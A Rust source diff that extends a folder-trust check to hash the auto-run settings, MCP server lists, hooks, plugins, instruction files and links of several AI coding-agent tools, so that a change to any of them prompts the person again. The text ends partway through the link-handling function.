@@ -12,7 +12,8 @@
 //! trust decision covers, and a changed hash asks again before the next
 //! agent starts there.
 //!
-//! What counts, per file (see [`CONFIG_FILES`]):
+//! What counts, per file (listed per agent tool in [`TOOLS`]; the set
+//! covers every tool's files whichever tool starts):
 //!
 //! - `.claude/settings.json`, `.claude/settings.local.json`: the keys that
 //!   run a command, load servers or plugins, set the agent's environment,
@@ -25,18 +26,29 @@
 //!   the agent records the person's own "always allow" answers), and only
 //!   while the person has turned that exception on ([`Options`]).
 //! - `.gemini/settings.json`: [`OTHER_AGENT_KEYS`].
-//! - `.mcp.json`, `.cursor/mcp.json`: the whole document; every entry is a
-//!   server to start or reach.
+//! - `.mcp.json`, `.cursor/mcp.json`, `.vscode/mcp.json`: the whole
+//!   document; every entry is a server to start or reach.
+//! - `opencode.json(c)` (at the folder or in `.opencode/`),
+//!   `.amp/settings.json(c)`, `.cursor/hooks.json`, `.codex/config.toml`:
+//!   the whole document (servers, plugins, hooks, formatters, notify
+//!   commands, permissions, providers, agents and their prompts all live
+//!   there). The files their `instructions` name are covered by their
+//!   bytes (a pattern is matched inside the repository; a web address is
+//!   listed as not covered).
 //! - `.vscode/tasks.json`: the whole document when any task in it runs on
 //!   folder open (`runOn: folderOpen`), else nothing.
-//! - Instructions the agent follows, by their bytes: [`INSTRUCTION_FILES`]
-//!   in each folder of the chain, the files named [`NESTED_INSTRUCTION_NAMES`]
-//!   anywhere under the repository's top (an agent loads them when it works
-//!   in that folder), `.cursorrules`, and every file under [`AGENT_DIRS`]
-//!   (rules, commands, sub-agents, skills with their bundled scripts).
-//!   Files they import with `@path` are followed inside the repository,
+//! - Instructions the agent follows, by their bytes: each tool's
+//!   instruction files in each folder of the chain, the files named
+//!   [`NESTED_INSTRUCTION_NAMES`] anywhere under the repository's top (an
+//!   agent loads them when it works in that folder), `.cursorrules`, and
+//!   every file under each tool's folders (rules, commands, sub-agents,
+//!   skills with their bundled scripts, plugins, extensions). Files they
+//!   import with `@path` are followed inside the repository,
 //!   [`IMPORT_DEPTH`] deep; an import that leads outside it is listed as not
-//!   covered.
+//!   covered. A link inside those folders is covered by the bytes of the
+//!   file it points at inside the repository and by where it points; a link
+//!   that leads out of the repository, or to a folder no tool's folder
+//!   covers, refuses the set (a link to a folder is never followed).
 //! - `.gemini/.env`: its bytes (the agent's environment).
 //! - The files those settings name inside the folder, by their bytes
 //!   ([`ContentSet::add_argv`] over every string of the covered keys, with
@@ -73,15 +85,131 @@ use sha2::{Digest, Sha256};
 
 use crate::content_trust::{hash_file, ContentSet};
 
-/// The files read, relative to each folder, and how each is read.
-pub const CONFIG_FILES: [(&str, FileKind); 7] = [
-    (".claude/settings.json", FileKind::AgentSettings),
-    (".claude/settings.local.json", FileKind::AgentSettings),
-    (".mcp.json", FileKind::Servers),
-    (".gemini/settings.json", FileKind::OtherAgentSettings),
-    (".cursor/mcp.json", FileKind::Servers),
-    (".vscode/tasks.json", FileKind::Tasks),
-    (".cursorrules", FileKind::Rules),
+/// The auto-run files of one agent tool the app can launch, relative to
+/// each folder of the chain.
+#[derive(Debug, Clone, Copy)]
+pub struct ToolFiles {
+    /// The tool, by the name of its type in the app's agent tools
+    /// (`custom`: a tool the app does not know, and the editors).
+    pub tool: &'static str,
+    /// Files read as their kind says.
+    pub files: &'static [(&'static str, FileKind)],
+    /// Instruction files, by their bytes.
+    pub instructions: &'static [&'static str],
+    /// Folders whose every file is read by its bytes as the kind says.
+    pub dirs: &'static [(&'static str, FileKind)],
+}
+
+/// Every agent tool's auto-run files. The set covers all of them whichever
+/// tool starts (a folder's trust is one hash, and a custom tool may read any
+/// of them), so a tool the app launches never starts with a file it loads
+/// on its own left out. A tool type the app can launch has an entry here.
+pub const TOOLS: [ToolFiles; 8] = [
+    ToolFiles {
+        tool: "claude",
+        files: &[
+            (".claude/settings.json", FileKind::AgentSettings),
+            (LOCAL_SETTINGS, FileKind::AgentSettings),
+            (".mcp.json", FileKind::Servers),
+        ],
+        instructions: &["CLAUDE.md", "CLAUDE.local.md", ".claude/CLAUDE.md"],
+        dirs: &[
+            (".claude/commands", FileKind::Commands),
+            (".claude/agents", FileKind::Commands),
+            (".claude/skills", FileKind::Commands),
+            (".claude/rules", FileKind::Instructions),
+            (".claude/output-styles", FileKind::Instructions),
+        ],
+    },
+    ToolFiles {
+        tool: "opencode",
+        files: &[
+            ("opencode.json", FileKind::ToolSettings),
+            ("opencode.jsonc", FileKind::ToolSettings),
+            (".opencode/opencode.json", FileKind::ToolSettings),
+            (".opencode/opencode.jsonc", FileKind::ToolSettings),
+        ],
+        instructions: &["AGENTS.md", "CLAUDE.md"],
+        // Plugins (code run at start), agents, commands, modes and tools,
+        // and what they import from beside them.
+        dirs: &[(".opencode", FileKind::Commands)],
+    },
+    ToolFiles {
+        tool: "codex",
+        files: &[(".codex/config.toml", FileKind::ToolSettingsToml)],
+        instructions: &["AGENTS.md", "AGENTS.override.md"],
+        dirs: &[
+            (".codex", FileKind::Commands),
+            (".agents", FileKind::Commands),
+        ],
+    },
+    ToolFiles {
+        tool: "gemini",
+        files: &[
+            (".gemini/settings.json", FileKind::OtherAgentSettings),
+            (".gemini/.env", FileKind::Rules),
+        ],
+        instructions: &["GEMINI.md", "AGENTS.md"],
+        // Commands, extensions (with their servers), the system prompt
+        // file.
+        dirs: &[(".gemini", FileKind::Commands)],
+    },
+    ToolFiles {
+        tool: "copilot",
+        files: &[
+            (".vscode/mcp.json", FileKind::Servers),
+            (".mcp.json", FileKind::Servers),
+        ],
+        instructions: &[
+            ".github/copilot-instructions.md",
+            "AGENTS.md",
+            "CLAUDE.md",
+            "GEMINI.md",
+        ],
+        dirs: &[
+            (".github/instructions", FileKind::Instructions),
+            (".github/agents", FileKind::Commands),
+            (".github/prompts", FileKind::Commands),
+            (".github/skills", FileKind::Commands),
+            (".github/hooks", FileKind::Commands),
+            (".claude/skills", FileKind::Commands),
+        ],
+    },
+    ToolFiles {
+        tool: "kimi",
+        files: &[],
+        instructions: &["AGENTS.md"],
+        dirs: &[
+            (".kimi", FileKind::Commands),
+            (".agents", FileKind::Commands),
+        ],
+    },
+    ToolFiles {
+        tool: "amp",
+        files: &[
+            (".amp/settings.json", FileKind::ToolSettings),
+            (".amp/settings.jsonc", FileKind::ToolSettings),
+        ],
+        instructions: &["AGENTS.md", "AGENT.md", "CLAUDE.md"],
+        dirs: &[
+            (".amp", FileKind::Commands),
+            (".agents", FileKind::Commands),
+        ],
+    },
+    // A tool the app does not know, and the editors whose files agent
+    // tools read or that run on their own when the folder opens.
+    ToolFiles {
+        tool: "custom",
+        files: &[
+            (".vscode/tasks.json", FileKind::Tasks),
+            (".vscode/mcp.json", FileKind::Servers),
+            (".cursor/mcp.json", FileKind::Servers),
+            (".cursor/hooks.json", FileKind::ToolSettings),
+            (".cursorrules", FileKind::Rules),
+        ],
+        instructions: &["AGENTS.md"],
+        dirs: &[(RULES_DIR, FileKind::Rules)],
+    },
 ];
 
 /// The folder of rules files, every file under it read by its bytes.
@@ -91,36 +219,48 @@ pub const RULES_DIR: &str = ".cursor/rules";
 /// "always allow" answers.
 pub const LOCAL_SETTINGS: &str = ".claude/settings.local.json";
 
-/// Instruction files read in each folder of the chain, by their bytes.
-pub const INSTRUCTION_FILES: [&str; 6] = [
-    "CLAUDE.md",
-    "CLAUDE.local.md",
-    ".claude/CLAUDE.md",
-    "AGENTS.md",
-    "GEMINI.md",
-    ".github/copilot-instructions.md",
-];
+/// The files of [`TOOLS`] read as their kind says, each once, in order.
+pub fn config_files() -> Vec<(&'static str, FileKind)> {
+    let mut out: Vec<(&'static str, FileKind)> = Vec::new();
+    for (name, kind) in TOOLS.iter().flat_map(|t| t.files.iter().copied()) {
+        if !out.iter().any(|(n, _)| *n == name) {
+            out.push((name, kind));
+        }
+    }
+    out
+}
+
+/// The instruction files of [`TOOLS`], each once.
+pub fn instruction_files() -> Vec<&'static str> {
+    let mut out: Vec<&'static str> = Vec::new();
+    for name in TOOLS.iter().flat_map(|t| t.instructions.iter().copied()) {
+        if !out.contains(&name) {
+            out.push(name);
+        }
+    }
+    out
+}
+
+/// The folders of [`TOOLS`], each once.
+pub fn agent_dirs() -> Vec<(&'static str, FileKind)> {
+    let mut out: Vec<(&'static str, FileKind)> = Vec::new();
+    for (name, kind) in TOOLS.iter().flat_map(|t| t.dirs.iter().copied()) {
+        if !out.iter().any(|(n, _)| *n == name) {
+            out.push((name, kind));
+        }
+    }
+    out
+}
 
 /// Instruction files an agent loads from any folder it works in: read
 /// wherever they are under the repository's top (names compared without
 /// case).
-pub const NESTED_INSTRUCTION_NAMES: [&str; 4] =
-    ["CLAUDE.md", "CLAUDE.local.md", "AGENTS.md", "GEMINI.md"];
-
-/// Other files read in each folder of the chain by their bytes: an agent's
-/// environment file.
-pub const BYTE_FILES: [&str; 1] = [".gemini/.env"];
-
-/// Folders whose every file is read by its bytes, in each folder of the
-/// chain: rules, commands, sub-agents and skills (with the scripts they
-/// bundle), and instruction files.
-pub const AGENT_DIRS: [(&str, FileKind); 6] = [
-    (RULES_DIR, FileKind::Rules),
-    (".claude/commands", FileKind::Commands),
-    (".claude/agents", FileKind::Commands),
-    (".claude/skills", FileKind::Commands),
-    (".gemini/commands", FileKind::Commands),
-    (".github/instructions", FileKind::Instructions),
+pub const NESTED_INSTRUCTION_NAMES: [&str; 5] = [
+    "CLAUDE.md",
+    "CLAUDE.local.md",
+    "AGENTS.md",
+    "AGENTS.override.md",
+    "GEMINI.md",
 ];
 
 // The walk for nested instruction files leaves no folder out. Installed
@@ -148,7 +288,7 @@ pub const BYTES_CAP: u64 = 32 * 1024 * 1024;
 /// How many `@path` imports deep instruction files are followed (the
 /// agents follow no deeper).
 pub const IMPORT_DEPTH: usize = 5;
-/// How deep a folder of [`AGENT_DIRS`] is read. Deeper is refused.
+/// How deep a folder of [`agent_dirs`] is read. Deeper is refused.
 pub const DIR_DEPTH: usize = 16;
 
 /// The keys of a `.claude/settings*.json` that are covered: each runs a
@@ -235,6 +375,12 @@ pub enum FileKind {
     OtherAgentSettings,
     /// A list of servers to start: the whole document.
     Servers,
+    /// An agent tool's settings (JSON with comments) whose keys start
+    /// servers, load plugins, run hooks and formatters, name instruction
+    /// files and set permissions and providers: the whole document.
+    ToolSettings,
+    /// An agent tool's settings in TOML: the whole document.
+    ToolSettingsToml,
     /// An editor's tasks: the whole document when a task runs on open.
     Tasks,
     /// Rules the agent follows: the bytes.
@@ -310,11 +456,24 @@ pub enum ConfigState {
     },
     /// Covered by its bytes as they are (a rules file).
     Whole { sha256: String, bytes: u64 },
+    /// A link inside an agent folder to a file inside the repository:
+    /// covered by where it points (`target`, relative to the repository's
+    /// top) and by the bytes of that file.
+    Link {
+        target: String,
+        sha256: String,
+        bytes: u64,
+    },
 }
 
 impl ConfigState {
     fn hash_part(&self) -> String {
         match self {
+            ConfigState::Link {
+                target,
+                sha256,
+                bytes,
+            } => format!("link\0{target}\0{sha256}\0{bytes}"),
             ConfigState::Read { canonical } => format!("read\0{canonical}"),
             ConfigState::Raw { sha256, bytes, .. } => format!("raw\0{sha256}\0{bytes}"),
             ConfigState::Whole { sha256, bytes } => format!("whole\0{sha256}\0{bytes}"),
@@ -374,6 +533,12 @@ pub struct AutorunSet {
     /// The nested repository each covered file found by the walk lies in,
     /// by the file's key and the repository folder's.
     nested: BTreeMap<String, String>,
+    /// The agent folders of the chain, resolved (not part of the hash).
+    agent_roots: Vec<PathBuf>,
+    /// The instruction files a tool's settings name, by the settings
+    /// file's key: read once the chain's own files are (not part of the
+    /// hash; what they lead to is).
+    named_instructions: Vec<(String, Vec<String>)>,
 }
 
 /// A folder the walk looked through, by how many files and folders it saw
@@ -424,13 +589,16 @@ pub fn is_autorun_path(path: &str) -> bool {
     let ends_with = |name: &str| p == name || p.ends_with(&format!("/{name}"));
     let under = |dir: &str| p.starts_with(&format!("{dir}/")) || p.contains(&format!("/{dir}/"));
     let lower = |s: &str| s.to_lowercase();
-    CONFIG_FILES.iter().any(|(name, _)| ends_with(name))
-        || INSTRUCTION_FILES.iter().any(|name| ends_with(&lower(name)))
+    config_files()
+        .iter()
+        .any(|(name, _)| ends_with(&lower(name)))
+        || instruction_files()
+            .iter()
+            .any(|name| ends_with(&lower(name)))
         || NESTED_INSTRUCTION_NAMES
             .iter()
             .any(|name| ends_with(&lower(name)))
-        || BYTE_FILES.iter().any(|name| ends_with(name))
-        || AGENT_DIRS.iter().any(|(dir, _)| under(dir))
+        || agent_dirs().iter().any(|(dir, _)| under(&lower(dir)))
         || under(".github/workflows")
         || under(".github/actions")
 }
@@ -633,6 +801,14 @@ pub fn parse_settings(text: &str) -> Result<Value, String> {
         .map_err(|e| e.to_string())
 }
 
+/// A TOML settings text as JSON values. TOML refuses a key named twice, so
+/// such a file is read raw like a JSON one.
+pub fn parse_toml_settings(text: &str) -> Result<Value, String> {
+    let text = text.strip_prefix('\u{feff}').unwrap_or(text);
+    let table: toml::Table = text.parse().map_err(|e: toml::de::Error| e.to_string())?;
+    serde_json::to_value(table).map_err(|e| e.to_string())
+}
+
 /// `v` as canonical JSON: object keys sorted, no whitespace.
 pub fn canonical(v: &Value) -> String {
     let mut out = String::new();
@@ -724,7 +900,9 @@ fn covered_part(kind: FileKind, doc: &Value, lists: bool) -> Result<Option<Value
             Value::Object(part)
         }
         FileKind::OtherAgentSettings => Value::Object(pick(&object(doc)?, &OTHER_AGENT_KEYS)),
-        FileKind::Servers => Value::Object(object(doc)?),
+        FileKind::Servers | FileKind::ToolSettings | FileKind::ToolSettingsToml => {
+            Value::Object(object(doc)?)
+        }
         FileKind::Tasks => {
             if !runs_on_folder_open(doc) {
                 return Ok(None);
@@ -805,6 +983,29 @@ fn named_strings(part: &Value) -> Vec<String> {
     out
 }
 
+/// The files a tool's settings read into themselves or load by path:
+/// `{file:<path>}` anywhere in a string, and a `file://` address.
+fn file_refs(part: &Value) -> Vec<String> {
+    let mut found = Vec::new();
+    strings(part, &mut found);
+    let mut out = Vec::new();
+    for s in found {
+        if let Some(rest) = s.strip_prefix("file://") {
+            out.push(rest.to_owned());
+        }
+        let mut at = s;
+        while let Some(i) = at.find("{file:") {
+            let rest = &at[i + "{file:".len()..];
+            let Some(end) = rest.find('}') else {
+                break;
+            };
+            out.push(rest[..end].trim().to_owned());
+            at = &rest[end..];
+        }
+    }
+    out
+}
+
 fn as_text(v: &Value) -> String {
     match v {
         Value::String(s) => s.clone(),
@@ -823,6 +1024,11 @@ fn env_of(v: Option<&Value>) -> Vec<(String, String)> {
         _ => Vec::new(),
     }
 }
+
+/// Adds one command card: where, what, a program and its arguments or a
+/// shell line, and the variables it sets.
+type AddCommand<'a> =
+    dyn FnMut(String, String, Option<Vec<String>>, Option<String>, Vec<(String, String)>) + 'a;
 
 /// The commands a covered part runs, for the prompt's cards.
 fn commands_of(kind: FileKind, file: &str, part: &Value) -> Vec<AutorunCommand> {
@@ -854,6 +1060,17 @@ fn commands_of(kind: FileKind, file: &str, part: &Value) -> Vec<AutorunCommand> 
                     .get("matcher")
                     .and_then(Value::as_str)
                     .filter(|m| !m.is_empty());
+                // An entry that is itself the command (an editor's hooks
+                // file), or a group of them.
+                if let Some(cmd) = g.get("command").and_then(Value::as_str) {
+                    add(
+                        format!("hooks.{event}[{i}]"),
+                        format!("{event} hook"),
+                        None,
+                        Some(cmd.to_owned()),
+                        Vec::new(),
+                    );
+                }
                 let hooks = g.get("hooks").and_then(Value::as_array);
                 for (j, h) in hooks.into_iter().flatten().enumerate() {
                     if let Some(cmd) = h.get("command").and_then(Value::as_str) {
@@ -922,27 +1139,32 @@ fn commands_of(kind: FileKind, file: &str, part: &Value) -> Vec<AutorunCommand> 
             }
         }
     }
-    if let Some(Value::Object(servers)) = doc.get("mcpServers") {
+    // Server lists under each tool's name for them: `mcp` (one tool's
+    // servers, each with its command as a list) only in a tool's own
+    // settings, where it has that shape.
+    let mut server_keys = vec!["mcpServers", "servers", "mcp_servers", "amp.mcpServers"];
+    if matches!(kind, FileKind::ToolSettings | FileKind::ToolSettingsToml) {
+        server_keys.push("mcp");
+    }
+    for key in server_keys {
+        let Some(Value::Object(servers)) = doc.get(key) else {
+            continue;
+        };
         for (name, s) in servers {
-            let Some(cmd) = s.get("command").and_then(Value::as_str) else {
+            let Some(argv) = argv_of(s) else {
                 continue;
             };
-            let mut argv = vec![cmd.to_owned()];
-            argv.extend(
-                s.get("args")
-                    .and_then(Value::as_array)
-                    .into_iter()
-                    .flatten()
-                    .map(as_text),
-            );
             add(
-                format!("mcpServers.{name}"),
+                format!("{key}.{name}"),
                 format!("server {name}"),
                 Some(argv),
                 None,
-                env_of(s.get("env")),
+                env_of(s.get("env").or_else(|| s.get("environment"))),
             );
         }
+    }
+    if matches!(kind, FileKind::ToolSettings | FileKind::ToolSettingsToml) {
+        tool_commands_of(doc, &mut add);
     }
     if kind == FileKind::Tasks {
         if let Some(tasks) = doc.get("tasks").and_then(Value::as_array) {
@@ -991,6 +1213,95 @@ fn commands_of(kind: FileKind, file: &str, part: &Value) -> Vec<AutorunCommand> 
         }
     }
     out
+}
+
+/// A program and its arguments as an entry gives them: `command` as a
+/// list, or `command` with `args`.
+fn argv_of(entry: &Value) -> Option<Vec<String>> {
+    match entry.get("command")? {
+        Value::Array(words) if !words.is_empty() => Some(words.iter().map(as_text).collect()),
+        Value::String(cmd) => {
+            let mut argv = vec![cmd.clone()];
+            argv.extend(
+                entry
+                    .get("args")
+                    .and_then(Value::as_array)
+                    .into_iter()
+                    .flatten()
+                    .map(as_text),
+            );
+            Some(argv)
+        }
+        _ => None,
+    }
+}
+
+/// The commands an agent tool's own settings run: plugins it loads at
+/// start, the commands it runs on events, formatters and language servers
+/// it starts.
+fn tool_commands_of(doc: &serde_json::Map<String, Value>, add: &mut AddCommand<'_>) {
+    if let Some(Value::Array(plugins)) = doc.get("plugin") {
+        for (i, p) in plugins.iter().enumerate() {
+            add(
+                format!("plugin[{i}]"),
+                "plugin, run when the agent starts".to_owned(),
+                Some(vec![as_text(p)]),
+                None,
+                Vec::new(),
+            );
+        }
+    }
+    if let Some(argv) = doc.get("notify").and_then(Value::as_array) {
+        add(
+            "notify".to_owned(),
+            "notify command, run on agent events".to_owned(),
+            Some(argv.iter().map(as_text).collect()),
+            None,
+            Vec::new(),
+        );
+    }
+    for (key, what) in [
+        ("formatter", "formatter, run on files the agent edits"),
+        ("lsp", "language server, started for files the agent reads"),
+    ] {
+        if let Some(Value::Object(entries)) = doc.get(key) {
+            for (name, e) in entries {
+                if let Some(argv) = argv_of(e) {
+                    add(
+                        format!("{key}.{name}"),
+                        format!("{what} ({name})"),
+                        Some(argv),
+                        None,
+                        env_of(e.get("environment").or_else(|| e.get("env"))),
+                    );
+                }
+            }
+        }
+    }
+    if let Some(Value::Object(hooks)) = doc.get("experimental").and_then(|e| e.get("hook")) {
+        for (event, v) in hooks {
+            let mut lists: Vec<(String, &Value)> = Vec::new();
+            match v {
+                Value::Object(by_glob) => {
+                    lists.extend(by_glob.iter().map(|(g, l)| (format!("{event}.{g}"), l)))
+                }
+                other => lists.push((event.clone(), other)),
+            }
+            for (at, list) in lists {
+                for (i, h) in list.as_array().into_iter().flatten().enumerate() {
+                    if let Some(argv) = argv_of(h) {
+                        add(
+                            format!("experimental.hook.{at}[{i}]"),
+                            format!("{event} hook"),
+                            Some(argv),
+                            None,
+                            env_of(h.get("environment")),
+                        );
+                    }
+                }
+            }
+        }
+    }
 }
 
 fn sha256_hex(bytes: &[u8]) -> String {
@@ -1483,6 +1794,148 @@ fn largest_of(sizes: &BTreeMap<Vec<String>, (u64, bool)>) -> Vec<LargeFolder> {
     out.into_iter().map(|(_, f)| f).collect()
 }
 
+/// Why matching a pattern stopped.
+#[derive(Debug, PartialEq, Eq)]
+enum GlobStop {
+    /// The pattern leads out of the repository.
+    Outside,
+    /// A reading bound passed: the set is refused for it.
+    Bound(String),
+}
+
+/// The most folders one pattern of instruction files lists.
+const GLOB_FOLDERS: usize = 20_000;
+
+/// Whether `name` matches one pattern segment (`*` any run, `?` one
+/// character, anything else itself). Both come from the folder, so the
+/// match never backtracks more than once per character: at most the
+/// product of their lengths in steps.
+fn segment_matches(pattern: &str, name: &str) -> bool {
+    let p: Vec<char> = pattern.chars().collect();
+    let n: Vec<char> = name.chars().collect();
+    let (mut pi, mut ni) = (0usize, 0usize);
+    // The last `*` seen, and where in the name it was tried from.
+    let mut star: Option<(usize, usize)> = None;
+    while ni < n.len() {
+        if pi < p.len() && (p[pi] == '?' || (p[pi] != '*' && p[pi] == n[ni])) {
+            pi += 1;
+            ni += 1;
+        } else if pi < p.len() && p[pi] == '*' {
+            star = Some((pi, ni));
+            pi += 1;
+        } else if let Some((sp, sn)) = star {
+            pi = sp + 1;
+            ni = sn + 1;
+            star = Some((sp, sn + 1));
+        } else {
+            return false;
+        }
+    }
+    p[pi..].iter().all(|c| *c == '*')
+}
+
+/// The files under `base` that `pattern` (either separator; `*`, `?`
+/// and `**` for any folders) names, never leaving `top`. Links to folders
+/// are not followed; names starting with a dot are matched like any other
+/// (matching more only covers more).
+fn glob_files(base: &Path, top: &Path, pattern: &str) -> Result<Vec<PathBuf>, GlobStop> {
+    let named = Path::new(pattern);
+    let (mut at, rest) = if named.is_absolute() {
+        let Ok(rel) = named.strip_prefix(top) else {
+            return Err(GlobStop::Outside);
+        };
+        (top.to_path_buf(), rel.to_string_lossy().into_owned())
+    } else {
+        (base.to_path_buf(), pattern.to_owned())
+    };
+    let mut segments: Vec<String> = Vec::new();
+    for seg in rest.split(['/', '\\']) {
+        match seg {
+            "" | "." => {}
+            ".." if segments.is_empty() => {
+                if !at.pop() || !at.starts_with(top) {
+                    return Err(GlobStop::Outside);
+                }
+            }
+            ".." => return Err(GlobStop::Outside),
+            s => segments.push(s.to_owned()),
+        }
+    }
+    if segments.is_empty() {
+        return Ok(Vec::new());
+    }
+    let mut out = Vec::new();
+    let mut listed = 0usize;
+    // (folder, index of the next segment, folders deep)
+    let mut todo = vec![(at, 0usize, 0usize)];
+    while let Some((dir, i, depth)) = todo.pop() {
+        let seg = &segments[i];
+        let last = i + 1 == segments.len();
+        // `**` stands for no folder too: the next segment is matched here.
+        if seg == "**" && !last {
+            todo.push((dir.clone(), i + 1, depth));
+        }
+        let wild = seg.contains(['*', '?']);
+        if !wild {
+            let next = dir.join(seg);
+            let Ok(meta) = std::fs::symlink_metadata(&next) else {
+                continue;
+            };
+            if last {
+                if !meta.is_dir() {
+                    out.push(next);
+                }
+            } else if meta.is_dir() {
+                todo.push((next, i + 1, depth + 1));
+            } else if meta.file_type().is_symlink() && next.is_dir() {
+                return Err(GlobStop::Bound(format!(
+                    "an instruction file entry ({pattern}) leads through a link to a folder, which is not followed"
+                )));
+            }
+            continue;
+        }
+        listed += 1;
+        if listed > GLOB_FOLDERS || depth > DIR_DEPTH * 4 {
+            return Err(GlobStop::Bound(format!(
+                "an instruction file pattern ({pattern}) names more folders than this check reads"
+            )));
+        }
+        let Ok(rd) = std::fs::read_dir(&dir) else {
+            continue;
+        };
+        for e in rd.flatten() {
+            let name = e.file_name().to_string_lossy().into_owned();
+            let Ok(ft) = e.file_type() else {
+                continue;
+            };
+            let path = e.path();
+            if seg == "**" {
+                if ft.is_dir() {
+                    todo.push((path, i, depth + 1));
+                } else if last {
+                    out.push(path);
+                }
+                continue;
+            }
+            if !segment_matches(seg, &name) {
+                continue;
+            }
+            if last {
+                if !ft.is_dir() {
+                    out.push(path);
+                }
+            } else if ft.is_dir() {
+                todo.push((path, i + 1, depth + 1));
+            } else if ft.is_symlink() && path.is_dir() {
+                return Err(GlobStop::Bound(format!(
+                    "an instruction file pattern ({pattern}) leads through a link to a folder, which is not followed"
+                )));
+            }
+        }
+    }
+    Ok(out)
+}
+
 impl AutorunSet {
     /// Read the set of the folders `folders` (the start folder first, then
     /// those above it, as [`chain`] gives them), with the default
@@ -1501,7 +1954,7 @@ impl AutorunSet {
         let (start_real, top_real) = (real(start), real(top));
         for (depth, folder) in folders.iter().enumerate() {
             let prefix = "../".repeat(depth);
-            for (name, kind) in CONFIG_FILES {
+            for (name, kind) in config_files() {
                 let path = folder.join(name);
                 if path.is_file() {
                     let lists = name != LOCAL_SETTINGS
@@ -1510,7 +1963,7 @@ impl AutorunSet {
                     set.add_file(top, folder, &format!("{prefix}{name}"), &path, kind, lists);
                 }
             }
-            for name in INSTRUCTION_FILES {
+            for name in instruction_files() {
                 let path = folder.join(name);
                 if path.is_file() {
                     set.add_file(
@@ -1523,24 +1976,24 @@ impl AutorunSet {
                     );
                 }
             }
-            for name in BYTE_FILES {
-                let path = folder.join(name);
-                if path.is_file() {
-                    set.add_file(
-                        top,
-                        folder,
-                        &format!("{prefix}{name}"),
-                        &path,
-                        FileKind::Rules,
-                        true,
-                    );
-                }
-            }
-            for (dir, kind) in AGENT_DIRS {
+        }
+        // The agent folders of the whole chain, as they really are: a link
+        // to a folder inside one of them is covered by that folder's own
+        // entries.
+        set.agent_roots = folders
+            .iter()
+            .flat_map(|f| agent_dirs().into_iter().map(move |(d, _)| f.join(d)))
+            .filter(|d| d.is_dir())
+            .filter_map(|d| std::fs::canonicalize(d).ok())
+            .collect();
+        for (depth, folder) in folders.iter().enumerate() {
+            let prefix = "../".repeat(depth);
+            for (dir, kind) in agent_dirs() {
                 set.add_dir(top, folder, &prefix, dir, kind);
             }
         }
         set.walk_nested(&start_real, &top_real, opts);
+        set.add_named_instructions(&start_real, &top_real);
         set.follow_imports(&start_real, &top_real);
         set
     }
@@ -1622,15 +2075,34 @@ impl AutorunSet {
                     READ_CAP / (1024 * 1024)
                 )),
                 (_, None) => Err("it is not UTF-8 text".to_owned()),
-                (_, Some(t)) => parse_settings(t)
-                    .map_err(|e| format!("it does not parse: {e}"))
-                    .and_then(|doc| covered_part(kind, &doc, lists)),
+                (_, Some(t)) => {
+                    let doc = if kind == FileKind::ToolSettingsToml {
+                        parse_toml_settings(t)
+                    } else {
+                        parse_settings(t)
+                    };
+                    doc.map_err(|e| format!("it does not parse: {e}"))
+                        .and_then(|doc| covered_part(kind, &doc, lists))
+                }
             };
             match parsed {
                 Ok(None) => return,
                 Ok(Some(part)) => {
                     for s in named_strings(&part) {
                         self.scripts.add_argv(top, folder, &words_of(&s));
+                    }
+                    if matches!(kind, FileKind::ToolSettings | FileKind::ToolSettingsToml) {
+                        for f in file_refs(&part) {
+                            self.scripts.add_argv(top, folder, &[f]);
+                        }
+                        if let Some(list) = part.get("instructions") {
+                            let mut named = Vec::new();
+                            strings(list, &mut named);
+                            self.named_instructions.push((
+                                key.to_owned(),
+                                named.into_iter().map(str::to_owned).collect(),
+                            ));
+                        }
                     }
                     self.commands.extend(commands_of(kind, key, &part));
                     ConfigState::Read {
@@ -1661,24 +2133,106 @@ impl AutorunSet {
         );
     }
 
-    /// A link that is not followed, covered by where it points.
-    fn add_link(&mut self, key: String, path: PathBuf, kind: FileKind) {
+    /// A link inside an agent folder. The agent reads what it points at, so
+    /// a link to a file inside the repository (`top`) is covered by where
+    /// it points and by that file's bytes: a later change to the file asks
+    /// again. A link to a folder is never followed: one inside a folder
+    /// whose files are covered on their own ([`agent_dirs`]) is covered by
+    /// where it points; any other refuses the set, as does a link that
+    /// leads out of the repository (listed as not covered). A link that
+    /// points at nothing is covered by where it points (a file appearing
+    /// there changes the set).
+    fn add_link(&mut self, top: &Path, key: String, path: PathBuf, kind: FileKind) {
+        if self.refusal.is_some() {
+            return;
+        }
         let target = std::fs::read_link(&path)
             .map(|t| t.display().to_string())
             .unwrap_or_default();
-        let reason = format!("a link to {target}, not followed");
-        self.configs.insert(
-            key,
-            ConfigFile {
-                kind,
-                state: ConfigState::Raw {
-                    sha256: sha256_hex(reason.as_bytes()),
-                    bytes: 0,
-                    reason,
+        let top_real = std::fs::canonicalize(top).unwrap_or_else(|_| top.to_path_buf());
+        let raw = |reason: String| ConfigState::Raw {
+            sha256: sha256_hex(reason.as_bytes()),
+            bytes: 0,
+            reason,
+        };
+        let insert = |set: &mut AutorunSet, state: ConfigState, text: Option<String>| {
+            set.configs.insert(
+                key.clone(),
+                ConfigFile {
+                    kind,
+                    state,
+                    path: path.clone(),
+                    text,
                 },
-                path,
-                text: None,
+            );
+        };
+        let Ok(real) = std::fs::canonicalize(&path) else {
+            insert(
+                self,
+                raw(format!("a link to {target}, which points at nothing")),
+                None,
+            );
+            return;
+        };
+        if !real.starts_with(&top_real) {
+            self.not_covered.insert(
+                key.clone(),
+                format!("a link to {}, outside the repository", real.display()),
+            );
+            self.refuse(format!(
+                "{key} is a link to a file or folder outside the repository, whose content cannot be covered"
+            ));
+            return;
+        }
+        let rel = rel_parts(&top_real, &real)
+            .map(|p| p.join("/"))
+            .unwrap_or_default();
+        if real.is_dir() {
+            if self.agent_roots.iter().any(|r| real.starts_with(r)) {
+                insert(
+                    self,
+                    raw(format!("a link to the folder {rel}, covered on its own")),
+                    None,
+                );
+            } else {
+                self.refuse(format!(
+                    "{key} is a link to the folder {rel}, which is not followed, so what it holds cannot be covered"
+                ));
+            }
+            return;
+        }
+        let read = match read_file(&real) {
+            Ok(r) => r,
+            Err(e) => {
+                insert(
+                    self,
+                    raw(format!("a link to {rel}, which cannot be read: {e}")),
+                    None,
+                );
+                return;
+            }
+        };
+        let (sha256, bytes, text) = match &read {
+            Read::Bytes(b) => (
+                sha256_hex(b),
+                b.len() as u64,
+                (!b.contains(&0))
+                    .then(|| String::from_utf8(b.clone()).ok())
+                    .flatten(),
+            ),
+            Read::Large { sha256, bytes } => (sha256.clone(), *bytes, None),
+        };
+        if !self.budget(bytes) {
+            return;
+        }
+        insert(
+            self,
+            ConfigState::Link {
+                target: rel,
+                sha256,
+                bytes,
             },
